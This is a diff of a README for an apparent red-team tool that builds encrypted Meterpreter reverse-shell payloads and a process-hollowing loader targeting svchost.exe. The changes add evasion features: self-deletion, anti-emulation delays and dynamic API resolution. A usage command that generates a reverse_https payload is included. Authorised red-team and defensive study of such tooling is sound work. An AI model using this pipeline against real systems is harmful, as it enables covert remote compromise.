@@ -1,38 +1,40 @@
 
-# 💻  RedCloak — AES Shellcode Builder & Loader
+# RedCloak — AES Shellcode Builder & Loader
 
-RedCloak is a red-team automation framework that generates AES‑encrypted Meterpreter shellcode, embeds it into a C# process-hollowing loader, and optionally produces a PowerShell reflective loader — all in one workflow.
+RedCloak is a red-team automation framework that generates AES-encrypted Meterpreter shellcode, embeds it into a C# process-hollowing loader, and optionally produces a PowerShell reflective loader — all in one workflow.
 
-It bridges WSL + msfvenom + MSBuild + CryptoAPI to give operators a fast, repeatable payload pipeline without touching Metasploit internals manually.
+Builds entirely from Linux (Kali, WSL, any distro) and produces a .NET EXE that runs on Windows 10/11 targets.
 
-> ⚠️ This tool is designed strictly for educational, red-team, and lab environments.
+> This tool is designed strictly for educational, red-team, and lab environments.
 
 ---
 
-## ✨ Features
+## Features
 
 Automatically generates:
 
 - `windows/x64/meterpreter/reverse_tcp`
 - `windows/x64/meterpreter/reverse_https`
-- Uses `msfvenom` via WSL
+- Uses `msfvenom` natively on Linux
 
 Encrypts raw shellcode using:
 
-- AES‑256
-- Windows CryptoAPI (SHA‑256 + CryptDeriveKey)
+- AES-256 (CryptoAPI-compatible)
+- SHA-256 key derivation, CBC mode, zero IV, PKCS7 padding
 
 Injects encrypted payload into a C# process hollowing loader:
 
 - Targets `svchost.exe`
 - Entry point overwrite
-- Runtime AES decryption in memory
+- Runtime AES decryption in memory via CryptoAPI
+- Self-deletes from disk before injection (NTFS stream rename)
+- Anti-emulation delay (randomized sleep with timing check)
+- APIs resolved dynamically via LoadLibrary/GetProcAddress (minimal IAT)
 
 Builds everything automatically using:
 
-- MSBuild
-- No Mono
-- No PowerShell compilation hacks
+- Mono `mcs` compiler (no Visual Studio or MSBuild needed)
+- Runs on any Linux system
 
 Generates a PowerShell reflection loader (`rev.ps1`):
 
@@ -49,46 +51,29 @@ Clean output structure per payload:
 
 ---
 
-## ⚙️ Requirements
+## Requirements
 
-### Host (Windows)
-- Windows 10 / 11
+### Build Host (Linux)
+- Kali Linux, WSL, or any Linux distro
 - Python 3.8+
-- Visual Studio 2022 (MSBuild installed)
-- WSL enabled
-
-### WSL / Linux
-- Metasploit Framework (`msfvenom`)
+- Mono (`mcs`) — `apt install mono-mcs`
+- Metasploit Framework (`msfvenom`) — `apt install metasploit-framework`
 
 ### Python Dependencies
 ```
-pip install colorama
+pip install pycryptodome colorama
 ```
+
+### Target (Windows)
+- Windows 10 / 11
+- .NET Framework 4.x (pre-installed on all modern Windows)
 
 ---
 
-## ⚙️ Configuration (`config.json`)
-
-RedCloak relies on a small configuration file:
-
-```json
-{
-  "MSBUILD_PATH": "C:/Program Files/Microsoft Visual Studio/2022/Preview/MSBuild/Current/Bin/MSBuild.exe",
-  "WSL_BASE": "/mnt/c/Users/Alien0ne/Desktop/RedCloak"
-}
-```
-
-- `MSBUILD_PATH` → Absolute path to `MSBuild.exe`
-- `WSL_BASE` → WSL-accessible directory where RedCloak resides
-
----
-
-## 🚀 Usage
-
-RedCloak is fully CLI-driven:
+## Usage
 
 ```
-python redcloak.py --lhost 127.0.0.1 --lport 443 --payload windows/x64/meterpreter/reverse_https
+python3 redcloak.py --lhost 127.0.0.1 --lport 443 --payload windows/x64/meterpreter/reverse_https
 ```
 
 ### Supported Payloads
@@ -101,7 +86,7 @@ python redcloak.py --lhost 127.0.0.1 --lport 443 --payload windows/x64/meterpret
 
 ---
 
-## 📦 Output Structure
+## Output Structure
 
 Each run produces a dedicated folder:
 
@@ -117,34 +102,24 @@ output/
 
 ---
 
-## 🧠 How It Works (High-Level)
+## How It Works (High-Level)
 
-1. `msfvenom` generates raw shellcode (via WSL)
-2. Shellcode is AES‑256 encrypted using CryptoAPI
+1. `msfvenom` generates raw shellcode (native Linux call)
+2. Shellcode is AES-256 encrypted using Python (CryptoAPI-compatible)
 3. AES key + ciphertext embedded into C# loader
-4. Loader:
+4. Loader compiled with Mono `mcs`
+5. Loader (on Windows target):
+    - Anti-emulation delay (15-30s randomized sleep with timing check)
+    - Self-deletes from disk (NTFS stream rename + cleanup)
+    - Decrypts shellcode in memory via CryptoAPI
     - Spawns suspended `svchost.exe`
-    - Overwrites entry point
-    - Decrypts shellcode in memory
+    - Overwrites entry point with decrypted shellcode
     - Resumes execution
-5. Optional PowerShell loader reflectively loads the EXE
+6. Optional PowerShell loader reflectively loads the EXE (self-deletion skipped)
 
 ---
 
-## 🧰 WSL Setup
-
-Install WSL with Kali Linux and dependencies:
-
-```bash
-wsl --install -d kali-linux
-sudo apt update && sudo apt install kali-linux-default -y
-```
-
-Ensure `msfvenom` is installed and available in `$PATH`.
-
----
-
-## ⚠️ Disclaimer
+## Disclaimer
 
 This project is provided for educational and authorized red-team use only.
 
@@ -158,5 +133,5 @@ The author takes no responsibility for:
 
 ---
 
-**Author**: Narasimha Tiruveedula  
+**Author**: Narasimha Tiruveedula
 **LinkedIn**: [https://www.linkedin.com/in/narasimhatiruveedula/](https://www.linkedin.com/in/narasimhatiruveedula/)
